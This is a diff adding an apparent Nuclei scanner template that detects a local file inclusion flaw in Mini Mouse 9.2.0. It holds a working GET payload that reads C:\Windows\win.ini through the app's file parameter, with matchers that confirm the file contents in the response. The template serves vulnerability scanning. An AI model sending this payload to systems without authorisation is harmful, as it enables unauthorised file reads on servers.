@@ -1,0 +1,25 @@
+id: minimouse-lfi
+info:
+  name: Mini Mouse 9.2.0 - Local File Inclusion
+  severity: high
+  tags:
+  - lfi
+  - edb
+  - minimouse
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/file=C:%5CWindows%5Cwin.ini'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: and
+    words:
+    - bit app support
+    - fonts
+    - extensions
